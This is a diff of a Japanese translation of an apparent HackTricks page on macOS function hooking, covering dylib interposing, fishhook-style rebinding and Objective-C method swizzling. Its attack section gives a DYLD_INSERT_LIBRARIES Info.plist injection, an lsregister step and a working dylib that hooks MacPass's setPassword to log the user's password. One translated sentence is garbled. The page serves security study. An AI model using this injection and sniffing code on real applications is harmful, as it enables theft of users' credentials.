@@ -1,50 +1,55 @@
-# macOS Function Hooking
+# <span class="translation-source-anchor" id="macos-function-hooking"></span>macOSの関数フック
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Function Interposing
+## <span class="translation-source-anchor" id="function-interposing"></span>関数のインターポージング
 
-**元の**関数と**置き換え先**の関数を参照する**function pointers**のタプルを含む **`__interpose` (`__DATA___interpose`)** セクション（または **`S_INTERPOSING`** フラグが付いたセクション）を持つ **dylib** を作成します。
+**dylib**を作成し、**`__interpose` (`__DATA___interpose`)** セクション（または **`S_INTERPOSING`** フラグが付いたセクション）に、次を参照する**関数ポインター**のタプルを含めます。**元の**関数と**置き換え後の**関数。
 
-次に、**`DYLD_INSERT_LIBRARIES`** を使用して dylib を **inject** します（interposing はメインアプリがロードされる前に行う必要があります）。当然ながら、ここでも [**`DYLD_INSERT_LIBRARIES`** の使用に適用される **restrictions** が適用されます](macos-library-injection/index.html#check-restrictions)。
+次に、**`DYLD_INSERT_LIBRARIES`** を使ってdylibを**インジェクト**します（インターポージングはメインアプリの読み込み前に行う必要があります）。当然ながら、[**制限**は **`DYLD_INSERT_LIBRARIES`** の使用に適用され、ここでも同様です](macos-library-injection/index.html#check-restrictions)。
 
-### Interpose printf
+### <span class="translation-source-anchor" id="interpose-printf"></span>printfをインターポーズする
 
 {{#tabs}}
 {{#tab name="interpose.c"}}
+
 ```c:interpose.c" overflow="wrap
 // gcc -dynamiclib interpose.c -o interpose.dylib
 #include <stdio.h>
 #include <stdarg.h>
 
 int my_printf(const char *format, ...) {
-//va_list args;
-//va_start(args, format);
-//int ret = vprintf(format, args);
-//va_end(args);
+    //va_list args;
+    //va_start(args, format);
+    //int ret = vprintf(format, args);
+    //va_end(args);
 
-int ret = printf("Hello from interpose\n");
-return ret;
+    int ret = printf("Hello from interpose\n");
+    return ret;
 }
 
 __attribute__((used)) static struct { const void *replacement; const void *replacee; } _interpose_printf
 __attribute__ ((section ("__DATA,__interpose"))) = { (const void *)(unsigned long)&my_printf, (const void *)(unsigned long)&printf };
 ```
+
 {{#endtab}}
 
 {{#tab name="hello.c"}}
+
 ```c
 //gcc hello.c -o hello
 #include <stdio.h>
 
 int main() {
-printf("Hello World!\n");
-return 0;
+    printf("Hello World!\n");
+    return 0;
 }
 ```
+
 {{#endtab}}
 
 {{#tab name="interpose2.c"}}
+
 ```c
 // Just another way to define an interpose
 // gcc -dynamiclib interpose2.c -o interpose2.dylib
@@ -52,24 +57,26 @@ return 0;
 #include <stdio.h>
 
 #define DYLD_INTERPOSE(_replacement, _replacee) \
-__attribute__((used)) static struct { \
-const void* replacement; \
-const void* replacee; \
-} _interpose_##_replacee __attribute__ ((section("__DATA, __interpose"))) = { \
-(const void*) (unsigned long) &_replacement, \
-(const void*) (unsigned long) &_replacee \
-};
+    __attribute__((used)) static struct { \
+        const void* replacement; \
+        const void* replacee; \
+    } _interpose_##_replacee __attribute__ ((section("__DATA, __interpose"))) = { \
+        (const void*) (unsigned long) &_replacement, \
+        (const void*) (unsigned long) &_replacee \
+    };
 
 int my_printf(const char *format, ...)
 {
-int ret = printf("Hello from interpose\n");
-return ret;
+    int ret = printf("Hello from interpose\n");
+    return ret;
 }
 
 DYLD_INTERPOSE(my_printf,printf);
 ```
+
 {{#endtab}}
 {{#endtabs}}
+
 ```bash
 DYLD_INSERT_LIBRARIES=./interpose.dylib ./hello
 Hello from interpose
@@ -77,32 +84,36 @@ Hello from interpose
 DYLD_INSERT_LIBRARIES=./interpose2.dylib ./hello
 Hello from interpose
 ```
+
 > [!WARNING]
-> **`DYLD_PRINT_INTERPOSING`** env variableは、interposingのデバッグに使用でき、interposeプロセスを出力します。
+> **`DYLD_PRINT_INTERPOSING`** 環境変数を使うと、インターポージングをデバッグし、その処理を出力できます。
 
-また、**interposingはプロセスとロードされたライブラリの間で発生する**ことにも注意してください。shared library cacheでは機能しません。
+また、**インターポージングはプロセスと読み込まれたライブラリの間で行われる**ため、共有ライブラリキャッシュには作用しない点にも注意してください。
 
-### Dynamic Interposing
+### <span class="translation-source-anchor" id="dynamic-interposing"></span>動的インターポージング
 
-現在では、**`dyld_dynamic_interpose`**関数を使用して、動的に関数をinterposeすることも可能です。これにより、**最初から**行うのではなく、**runtime**で**プログラムによって**関数をinterposeできます。
+現在では、関数 **`dyld_dynamic_interpose`** を使って、関数を動的にインターポーズすることもできます。これにより、関数を**実行時**に**プログラムから**インターポーズできます。**起動時**に行う必要はありません。
 
-必要なのは、**置き換える関数とreplacement**関数の**tuples**を指定することだけです。
+必要なのは、置き換える**関数と置き換え後の関数**の**タプル**を指定することだけです。
+
 ```c
 struct dyld_interpose_tuple {
-const void* replacement;
-const void* replacee;
+    const void* replacement;
+    const void* replacee;
 };
 extern void dyld_dynamic_interpose(const struct mach_header* mh,
-const struct dyld_interpose_tuple array[], size_t count);
+        const struct dyld_interpose_tuple array[], size_t count);
 ```
-### Import Table Rebinding (fishhook-style)
 
-すでに対象プロセス**内で**コード実行が可能で、対象を再起動せずに**imported C function**をhookしたい場合、非常によく使われる基本手法が**symbol rebinding**（**`fishhook`**によって広く知られるようになった手法）です。
+### <span class="translation-source-anchor" id="import-table-rebinding-fishhook-style"></span>インポートテーブルの再バインド（fishhook方式）
 
-**`__interpose`**セクションを使用する代わりに、この手法ではMach-Oメタデータ（`__LINKEDIT` -> indirect symbol table -> `__la_symbol_ptr` / `__nl_symbol_ptr`）を走査し、現在のimageが使用するimport slotを**上書き**します。これは、**すでに実行中の**プロセス内の関数をhookしたり、`rebind_symbols_image`を使って**1つのimageだけ**をhookしたりする場合に非常に便利です。<sup>[[2]](#references)</sup>
+すでに**プロセス内で**コードを実行でき、対象を再起動せずに**インポートされたC関数**をフックしたい場合、よく使われる手法が**シンボルの再バインド**です（**`fishhook`** によって広く知られるようになりました）。
+
+**`__interpose`** セクションを使う代わりに、この手法ではMach-Oメタデータ（`__LINKEDIT` -> 間接シンボルテーブル -> `__la_symbol_ptr` / `__nl_symbol_ptr`）をたどり、現在のイメージが使用する**インポートスロットを上書き**します。これは**すでに実行中の**プロセス内の関数や、**`rebind_symbols_image`** を使って**特定の1つのイメージだけ**の関数をフックするのに非常に便利です。<sup>[[2]](#references)</sup>
 
 > [!TIP]
-> これは、実際に**import pointer**を経由する呼び出しにのみ影響します。対象関数が同じimage内から直接**呼び出される**場合、書き換え可能なimported slotは存在しないため、この手法ではそのcall siteを検出できません。
+> これは、実際に**インポートポインター**を経由する呼び出しにのみ影響します。対象の関数が**同じイメージ内から直接呼び出される**場合、書き換え可能なインポートスロットがないため、この手法ではその呼び出し箇所を捉えられません。
+
 ```c
 // clang -dynamiclib fishhook_demo.c fishhook.c -o fishhook_demo.dylib
 #include <stdio.h>
@@ -112,43 +123,45 @@ const struct dyld_interpose_tuple array[], size_t count);
 static int (*real_close)(int);
 
 int hooked_close(int fd) {
-fprintf(stderr, "[+] close(%d)\n", fd);
-return real_close(fd);
+    fprintf(stderr, "[+] close(%d)\n", fd);
+    return real_close(fd);
 }
 
 __attribute__((constructor))
 static void install(void) {
-struct rebinding rb = {"close", hooked_close, (void *)&real_close};
-rebind_symbols(&rb, 1);
+    struct rebinding rb = {"close", hooked_close, (void *)&real_close};
+    rebind_symbols(&rb, 1);
 }
 ```
 
 ```bash
 DYLD_INSERT_LIBRARIES=./fishhook_demo.dylib ./hello
 ```
-最近の macOS バージョンでは、多くの rebinding 対象が書き込み可能な **`__DATA`** ページ内に存在しなくなっています。通常、rebinder はポインターを patch する前に、**`__DATA_CONST`** を一時的に書き込み可能にする必要があります。さらに、Apple Silicon / **`arm64e`** では、認証済みポインターと **`__AUTH_CONST.__auth_got`** 内の追加の間接参照を想定する必要があります。そのため、従来の lazy/non-lazy symbol pointer セクションだけをスキャンする rebinder では、一部の call site を見落とす可能性があります。<sup>[[3]](#references)</sup>
+
+最近のmacOSでは、多くの再バインド対象が書き込み可能な **`__DATA`** ページ上にありません。通常、再バインダーはポインターをパッチする前に、**`__DATA_CONST`** を書き込み可能な状態に一時的に変更する必要があります。さらに、Apple Silicon / **`arm64e`** では、**`__AUTH_CONST.__auth_got`** に認証済みポインターや追加の間接参照があると想定してください。そのため、従来の遅延／非遅延シンボルポインターセクションだけを走査する再バインダーでは、一部の呼び出し箇所を見落とす可能性があります。<sup>[[3]](#references)</sup>
 
 > [!CAUTION]
-> **`arm64e`** ABI は、多くの function pointer に **Pointer Authentication (PAC)** を使用します。Intel で機能していた無条件のポインター書き込みは、Apple Silicon 上で call site を壊す可能性があります。独自の rebinder や inline hooker を作成する場合は、**`<ptrauth.h>`** の **`ptrauth_sign_unauthenticated`** や **`ptrauth_auth_and_resign`** などの helper を使用できるよう準備し、特に **`arm64e`** target でテストしてください。
+> **`arm64e`** ABIでは、多くの関数ポインターに**ポインター認証（PAC）** が使われます。Intelで機能していた無条件のポインター書き込みは、Apple Siliconでは呼び出し箇所を壊す可能性があります。独自の再バインダーやインラインフッカーを作成する場合は、**`<ptrauth.h>`** のヘルパー（**`ptrauth_sign_unauthenticated`** や **`ptrauth_auth_and_resign`** など）を使えるように準備し、**`arm64e`** ターゲットで必ずテストしてください。
 
-**`__AUTH`**、**`__AUTH_CONST`**、**`__auth_got`** の詳細については、[このページ](../macos-apps-inspecting-debugging-and-fuzzing/objects-in-memory.md)を確認してください。
+**`__AUTH`**、**`__AUTH_CONST`**、**`__auth_got`** の詳細については、[こちらのページ](../macos-apps-inspecting-debugging-and-fuzzing/objects-in-memory.md)をご覧ください。
 
-## Method Swizzling
+## <span class="translation-source-anchor" id="method-swizzling"></span>メソッドスウィズリング
 
-ObjectiveC では、メソッドは次のように呼び出されます: **`[myClassInstance nameOfTheMethodFirstParam:param1 secondParam:param2]`**
+Objective-Cでは、メソッドは次のように呼び出されます：**`[myClassInstance nameOfTheMethodFirstParam:param1 secondParam:param2]`**
 
-必要なのは **object**、**method**、**params** です。そしてメソッドが呼び出されると、**`objc_msgSend`** 関数を使用して **msg が送信されます**: `int i = ((int (*)(id, SEL, NSString *, NSString *))objc_msgSend)(someObject, @selector(method1p1:p2:), value1, value2);`
+**オブジェクト**、**メソッド**、**パラメーター**が必要です。メソッドが呼び出されると、関数 **`objc_msgSend`** を使って**メッセージが送信されます**：`int i = ((int (*)(id, SEL, NSString *, NSString *))objc_msgSend)(someObject, @selector(method1p1:p2:), value1, value2);`
 
-object は **`someObject`**、method は **`@selector(method1p1:p2:)`**、arguments は **value1** と **value2** です。
+オブジェクトは **`someObject`**、メソッドは **`@selector(method1p1:p2:)`**、引数は**value1**と**value2**です。
 
-object の構造をたどることで、**names** とメソッド code への **pointers** が **located** されている **array of methods** に到達できます。<sup>[[1]](#references)</sup>
+オブジェクトの構造をたどると、メソッドコードの**名前**と**ポインター**が**格納されている** **メソッドの配列**にたどり着くことができます。<sup>[[1]](#references)</sup>
 
 > [!CAUTION]
-> メソッドと class は names に基づいてアクセスされるため、この情報は binary に保存されています。そのため、`otool -ov </path/bin>` または [`class-dump </path/bin>`](https://github.com/nygard/class-dump) を使って取得できます。
+> メソッドやクラスは名前に基づいてアクセスされるため、この情報はバイナリに格納されており、`otool -ov </path/bin>`または[`class-dump </path/bin>`](https://github.com/nygard/class-dump)で取得できることに注意してください。
 
-### Accessing the raw methods
+### <span class="translation-source-anchor" id="accessing-the-raw-methods"></span>メソッドの生データへのアクセス
 
-次の例のように、name、params の数、address などのメソッド情報にアクセスできます。
+次の例のように、メソッド名、パラメーター数、アドレスなどの情報にアクセスできます。
+
 ```objectivec
 // gcc -framework Foundation test.m -o test
 
@@ -157,69 +170,71 @@ object の構造をたどることで、**names** とメソッド code への **
 #import <objc/message.h>
 
 int main() {
-// Get class of the variable
-NSString* str = @"This is an example";
-Class strClass = [str class];
-NSLog(@"str's Class name: %s", class_getName(strClass));
+    // Get class of the variable
+    NSString* str = @"This is an example";
+    Class strClass = [str class];
+    NSLog(@"str's Class name: %s", class_getName(strClass));
 
-// Get parent class of a class
-Class strSuper = class_getSuperclass(strClass);
-NSLog(@"Superclass name: %@",NSStringFromClass(strSuper));
+    // Get parent class of a class
+    Class strSuper = class_getSuperclass(strClass);
+    NSLog(@"Superclass name: %@",NSStringFromClass(strSuper));
 
-// Get information about a method
-SEL sel = @selector(length);
-NSLog(@"Selector name: %@", NSStringFromSelector(sel));
-Method m = class_getInstanceMethod(strClass,sel);
-NSLog(@"Number of arguments: %d", method_getNumberOfArguments(m));
-NSLog(@"Implementation address: 0x%lx", (unsigned long)method_getImplementation(m));
+    // Get information about a method
+    SEL sel = @selector(length);
+    NSLog(@"Selector name: %@", NSStringFromSelector(sel));
+    Method m = class_getInstanceMethod(strClass,sel);
+    NSLog(@"Number of arguments: %d", method_getNumberOfArguments(m));
+    NSLog(@"Implementation address: 0x%lx", (unsigned long)method_getImplementation(m));
 
-// Iterate through the class hierarchy
-NSLog(@"Listing methods:");
-Class currentClass = strClass;
-while (currentClass != NULL) {
-unsigned int inheritedMethodCount = 0;
-Method* inheritedMethods = class_copyMethodList(currentClass, &inheritedMethodCount);
+    // Iterate through the class hierarchy
+    NSLog(@"Listing methods:");
+    Class currentClass = strClass;
+    while (currentClass != NULL) {
+        unsigned int inheritedMethodCount = 0;
+        Method* inheritedMethods = class_copyMethodList(currentClass, &inheritedMethodCount);
 
-NSLog(@"Number of inherited methods in %s: %u", class_getName(currentClass), inheritedMethodCount);
+        NSLog(@"Number of inherited methods in %s: %u", class_getName(currentClass), inheritedMethodCount);
 
-for (unsigned int i = 0; i < inheritedMethodCount; i++) {
-Method method = inheritedMethods[i];
-SEL selector = method_getName(method);
-const char* methodName = sel_getName(selector);
-unsigned long address = (unsigned long)method_getImplementation(m);
-NSLog(@"Inherited method name: %s (0x%lx)", methodName, address);
-}
+        for (unsigned int i = 0; i < inheritedMethodCount; i++) {
+            Method method = inheritedMethods[i];
+            SEL selector = method_getName(method);
+            const char* methodName = sel_getName(selector);
+            unsigned long address = (unsigned long)method_getImplementation(m);
+            NSLog(@"Inherited method name: %s (0x%lx)", methodName, address);
+        }
 
-// Free the memory allocated by class_copyMethodList
-free(inheritedMethods);
-currentClass = class_getSuperclass(currentClass);
-}
+        // Free the memory allocated by class_copyMethodList
+        free(inheritedMethods);
+        currentClass = class_getSuperclass(currentClass);
+    }
 
-// Other ways to call uppercaseString method
-if([str respondsToSelector:@selector(uppercaseString)]) {
-NSString *uppercaseString = [str performSelector:@selector(uppercaseString)];
-NSLog(@"Uppercase string: %@", uppercaseString);
-}
+    // Other ways to call uppercaseString method
+    if([str respondsToSelector:@selector(uppercaseString)]) {
+        NSString *uppercaseString = [str performSelector:@selector(uppercaseString)];
+        NSLog(@"Uppercase string: %@", uppercaseString);
+    }
 
-// Using objc_msgSend directly
-NSString *uppercaseString2 = ((NSString *(*)(id, SEL))objc_msgSend)(str, @selector(uppercaseString));
-NSLog(@"Uppercase string: %@", uppercaseString2);
+    // Using objc_msgSend directly
+    NSString *uppercaseString2 = ((NSString *(*)(id, SEL))objc_msgSend)(str, @selector(uppercaseString));
+    NSLog(@"Uppercase string: %@", uppercaseString2);
 
-// Calling the address directly
-IMP imp = method_getImplementation(class_getInstanceMethod(strClass, @selector(uppercaseString))); // Get the function address
-NSString *(*callImp)(id,SEL) = (typeof(callImp))imp; // Generates a function capable to method from imp
-NSString *uppercaseString3 = callImp(str,@selector(uppercaseString)); // Call the method
-NSLog(@"Uppercase string: %@", uppercaseString3);
+    // Calling the address directly
+    IMP imp = method_getImplementation(class_getInstanceMethod(strClass, @selector(uppercaseString))); // Get the function address
+    NSString *(*callImp)(id,SEL) = (typeof(callImp))imp; // Generates a function capable to method from imp
+    NSString *uppercaseString3 = callImp(str,@selector(uppercaseString)); // Call the method
+    NSLog(@"Uppercase string: %@", uppercaseString3);
 
-return 0;
+    return 0;
 }
 ```
-### Method Swizzling with method_exchangeImplementations
 
-関数 **`method_exchangeImplementations`** を使用すると、**ある関数の実装の** **アドレス**を**別の関数の実装のアドレスに変更**できます。
+### <span class="translation-source-anchor" id="method-swizzling-with-method_exchangeimplementations"></span>method_exchangeImplementationsによるメソッドスウィズリング
+
+関数 **`method_exchangeImplementations`** を使うと、ある関数の**実装**の**アドレス**を の**実装**を**もう一方の関数のものと**
 
 > [!CAUTION]
-> そのため、ある関数が呼び出されると、**もう一方の関数が実行されます**。
+> そのため、関数を呼び出すと、**もう一方の関数が実行されます**。
+
 ```objectivec
 //gcc -framework Foundation swizzle_str.m -o swizzle_str
 
@@ -237,42 +252,44 @@ return 0;
 @implementation NSString (SwizzleString)
 
 - (NSString *)swizzledSubstringFromIndex:(NSUInteger)from {
-NSLog(@"Custom implementation of substringFromIndex:");
+    NSLog(@"Custom implementation of substringFromIndex:");
 
-// Call the original method
-return [self swizzledSubstringFromIndex:from];
+    // Call the original method
+    return [self swizzledSubstringFromIndex:from];
 }
 
 @end
 
 int main(int argc, const char * argv[]) {
-// Perform method swizzling
-Method originalMethod = class_getInstanceMethod([NSString class], @selector(substringFromIndex:));
-Method swizzledMethod = class_getInstanceMethod([NSString class], @selector(swizzledSubstringFromIndex:));
-method_exchangeImplementations(originalMethod, swizzledMethod);
+    // Perform method swizzling
+    Method originalMethod = class_getInstanceMethod([NSString class], @selector(substringFromIndex:));
+    Method swizzledMethod = class_getInstanceMethod([NSString class], @selector(swizzledSubstringFromIndex:));
+    method_exchangeImplementations(originalMethod, swizzledMethod);
 
-// We changed the address of one method for the other
-// Now when the method substringFromIndex is called, what is really called is swizzledSubstringFromIndex
-// And when swizzledSubstringFromIndex is called, substringFromIndex is really called
+    // We changed the address of one method for the other
+    // Now when the method substringFromIndex is called, what is really called is swizzledSubstringFromIndex
+    // And when swizzledSubstringFromIndex is called, substringFromIndex is really called
 
-// Example usage
-NSString *myString = @"Hello, World!";
-NSString *subString = [myString substringFromIndex:7];
-NSLog(@"Substring: %@", subString);
+    // Example usage
+    NSString *myString = @"Hello, World!";
+    NSString *subString = [myString substringFromIndex:7];
+    NSLog(@"Substring: %@", subString);
 
-return 0;
+    return 0;
 }
 ```
+
 > [!WARNING]
-> この場合、**正規の**メソッドの**実装コード**が**メソッド**の**名前**を**検証**すると、この swizzling を**検出**して実行を阻止できる可能性があります。
+> この場合、**正規のメソッドの実装コード**が**メソッド**の**名前**を**検証**していると、このスウィズリングを **検出**し、実行を阻止する可能性があります。
 >
-> 以下の technique にはこの制限はありません。
+> 次の手法にはこの制限がありません。
 
-### Method Swizzling with method_setImplementation
+### <span class="translation-source-anchor" id="method-swizzling-with-method_setimplementation"></span>method_setImplementationによるメソッドスウィズリング
 
-前の形式は、一方のメソッドの実装をもう一方のメソッドの実装に変更しているため、奇妙です。**`method_setImplementation`** 関数を使用すると、ある**メソッドの** **実装**をもう一方のメソッドのものに**変更**できます。
+前述の方法は、2つのメソッドの実装を互いに入れ替えるため、少し変わっています。関数 **`method_setImplementation`** を使うと、**実装**を**別のメソッドのものに** **変更**できます。
 
-新しい実装から元の実装を呼び出す場合は、上書きする前に**元の実装のアドレスを保存**しておくことを忘れないでください。上書きした後では、そのアドレスを見つけるのがはるかに困難になるためです。
+新しい実装から元の実装を呼び出す場合は、上書きする前に**元の実装のアドレスを保存しておいてください**。後からそのアドレスを見つけるのは、はるかに難しくなります。
+
 ```objectivec
 #import <Foundation/Foundation.h>
 #import <objc/runtime.h>
@@ -289,69 +306,75 @@ static IMP original_substringFromIndex = NULL;
 @implementation NSString (Swizzlestring)
 
 - (NSString *)swizzledSubstringFromIndex:(NSUInteger)from {
-NSLog(@"Custom implementation of substringFromIndex:");
+    NSLog(@"Custom implementation of substringFromIndex:");
 
-// Call the original implementation using objc_msgSendSuper
-return ((NSString *(*)(id, SEL, NSUInteger))original_substringFromIndex)(self, _cmd, from);
+    // Call the original implementation using objc_msgSendSuper
+    return ((NSString *(*)(id, SEL, NSUInteger))original_substringFromIndex)(self, _cmd, from);
 }
 
 @end
 
 int main(int argc, const char * argv[]) {
-@autoreleasepool {
-// Get the class of the target method
-Class stringClass = [NSString class];
+    @autoreleasepool {
+        // Get the class of the target method
+        Class stringClass = [NSString class];
 
-// Get the swizzled and original methods
-Method originalMethod = class_getInstanceMethod(stringClass, @selector(substringFromIndex:));
+        // Get the swizzled and original methods
+        Method originalMethod = class_getInstanceMethod(stringClass, @selector(substringFromIndex:));
 
-// Get the function pointer to the swizzled method's implementation
-IMP swizzledIMP = method_getImplementation(class_getInstanceMethod(stringClass, @selector(swizzledSubstringFromIndex:)));
+        // Get the function pointer to the swizzled method's implementation
+        IMP swizzledIMP = method_getImplementation(class_getInstanceMethod(stringClass, @selector(swizzledSubstringFromIndex:)));
 
-// Swap the implementations
-// It return the now overwritten implementation of the original method to store it
-original_substringFromIndex = method_setImplementation(originalMethod, swizzledIMP);
+        // Swap the implementations
+        // It return the now overwritten implementation of the original method to store it
+        original_substringFromIndex = method_setImplementation(originalMethod, swizzledIMP);
 
-// Example usage
-NSString *myString = @"Hello, World!";
-NSString *subString = [myString substringFromIndex:7];
-NSLog(@"Substring: %@", subString);
+        // Example usage
+        NSString *myString = @"Hello, World!";
+        NSString *subString = [myString substringFromIndex:7];
+        NSLog(@"Substring: %@", subString);
 
-// Set the original implementation back
-method_setImplementation(originalMethod, original_substringFromIndex);
+        // Set the original implementation back
+        method_setImplementation(originalMethod, original_substringFromIndex);
 
-return 0;
-}
+        return 0;
+    }
 }
 ```
-## Hooking Attack Methodology
 
-このページでは、functions を hook するさまざまな方法について説明しました。ただし、いずれも攻撃対象の **process 内で code を実行する**必要があります。
+## <span class="translation-source-anchor" id="hooking-attack-methodology"></span>フック攻撃の手法
 
-そのために使用できる最も簡単な technique は、[environment variables 経由または hijacking による Dyld](macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md) を inject することです。ただし、[Dylib process injection](macos-ipc-inter-process-communication/index.html#dylib-process-injection-via-task-port) 経由でも実行できると思われます。
+このページでは、関数をフックするさまざまな方法について説明しました。ただし、いずれも**攻撃対象のプロセス内でコードを実行する**必要があります。
 
-ただし、どちらの方法も **unprotected** な binaries/processes に**限定**されます。制限事項の詳細については、それぞれの technique を確認してください。
+そのために最も簡単な手法は、環境変数を使って、または乗っ取りによって[Dyldを注入する](macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md)ことです。ただし、[Dylibプロセスインジェクション](macos-ipc-inter-process-communication/index.html#dylib-process-injection-via-task-port)でも実行できると思います。
 
-一方、function hooking attack は非常に特定の目的で行われます。attacker は通常、**process 内から sensitive information を盗む**ためにこれを実行します（そうでなければ、単に process injection attack を実行すればよいからです）。また、この sensitive information は MacPass など、user が downloaded した Apps 内に存在する可能性があります。
+ただし、どちらの方法も**保護されていない**バイナリ／プロセスに**限定されます**。各手法の制限については、それぞれを確認してください。
 
-したがって attacker vector は、vulnerability を見つけるか、application の signature を strip し、application の Info.plist を通じて **`DYLD_INSERT_LIBRARIES`** env variable を inject し、次のようなものを追加することになります:
+ただし、関数フッキング攻撃は非常に特化した手法であり、攻撃者は**プロセス内部から機密情報を盗み出す**ためにこれを行います（そうでなければ、単にプロセスインジェクション攻撃を行うでしょう）。また、この機密情報は、MacPassのようなユーザーがダウンロードしたアプリ内にある可能性があります。
+
+そのため、攻撃者は脆弱性を見つけるか、アプリケーションの署名を取り除き、アプリケーションのInfo.plistを通じて **`DYLD_INSERT_LIBRARIES`** 環境変数を注入し、次のようなものを追加します。
+
 ```xml
 <key>LSEnvironment</key>
 <dict>
-<key>DYLD_INSERT_LIBRARIES</key>
-<string>/Applications/Application.app/Contents/malicious.dylib</string>
+    <key>DYLD_INSERT_LIBRARIES</key>
+    <string>/Applications/Application.app/Contents/malicious.dylib</string>
 </dict>
 ```
-その後、アプリケーションを**再登録**します：
+
+次に、アプリケーションを**再登録**します。
+
 ```bash
 /System/Library/Frameworks/CoreServices.framework/Frameworks/LaunchServices.framework/Support/lsregister -f /Applications/Application.app
 ```
-その library に、Passwords、messages などの情報を exfiltrate する hooking code を追加します。
+
+そのライブラリに、パスワードやメッセージなどの情報を外部に持ち出すフッキングコードを追加します。
 
 > [!CAUTION]
-> 新しいバージョンの macOS では、アプリケーションのバイナリの**signature を strip**し、それが以前に実行されていた場合、macOS は**そのアプリケーションを実行しなくなる**ことに注意してください。
+> なお、新しいバージョンのmacOSでは、アプリケーションのバイナリから**署名を取り除き**、そのアプリケーションが以前に実行されていた場合、macOSは以後**そのアプリケーションを実行しません**。
 
-#### ライブラリの例
+#### <span class="translation-source-anchor" id="library-example"></span>ライブラリの例
+
 ```objectivec
 // gcc -dynamiclib -framework Foundation sniff.m -o sniff.dylib
 
@@ -368,29 +391,32 @@ static IMP real_setPassword = NULL;
 
 static BOOL custom_setPassword(id self, SEL _cmd, NSString* password, NSURL* keyFileURL)
 {
-// Function that will log the password and call the original setPassword(pass, file_path) method
-NSLog(@"[+] Password is: %@", password);
+    // Function that will log the password and call the original setPassword(pass, file_path) method
+    NSLog(@"[+] Password is: %@", password);
 
-// After logging the password call the original method so nothing breaks.
-return ((BOOL (*)(id,SEL,NSString*, NSURL*))real_setPassword)(self, _cmd,  password, keyFileURL);
+    // After logging the password call the original method so nothing breaks.
+    return ((BOOL (*)(id,SEL,NSString*, NSURL*))real_setPassword)(self, _cmd,  password, keyFileURL);
 }
 
 // Library constructor to execute
 __attribute__((constructor))
 static void customConstructor(int argc, const char **argv) {
-// Get the real method address to not lose it
-Class classMPDocument = NSClassFromString(@"MPDocument");
-Method real_Method = class_getInstanceMethod(classMPDocument, @selector(setPassword:keyFileURL:));
+    // Get the real method address to not lose it
+    Class classMPDocument = NSClassFromString(@"MPDocument");
+    Method real_Method = class_getInstanceMethod(classMPDocument, @selector(setPassword:keyFileURL:));
 
-// Make the original method setPassword call the fake implementation one
-IMP fake_IMP = (IMP)custom_setPassword;
-real_setPassword = method_setImplementation(real_Method, fake_IMP);
+    // Make the original method setPassword call the fake implementation one
+    IMP fake_IMP = (IMP)custom_setPassword;
+    real_setPassword = method_setImplementation(real_Method, fake_IMP);
 }
 ```
-## 参考資料
 
-- [1] [Method Swizzling - NSHipster](https://nshipster.com/method-swizzling/)
-- [2] [facebook/fishhook: Mach-O バイナリ内のシンボルを動的に再バインドするプロセスを簡略化するライブラリ](https://github.com/facebook/fishhook)
-- [3] [Pointer Authentication — Clang Documentation](https://clang.llvm.org/docs/PointerAuthentication.html)
+## <span class="translation-source-anchor" id="references"></span>参考資料
+
+- [1] [メソッドスウィズリング - NSHipster](https://nshipster.com/method-swizzling/)
+- [2] [facebook/fishhook：Mach-Oバイナリ内のシンボルを動的に再バインドする処理を簡略化するライブラリ](https://github.com/facebook/fishhook)
+- [3] [ポインター認証 — Clangドキュメント](https://clang.llvm.org/docs/PointerAuthentication.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
+
+
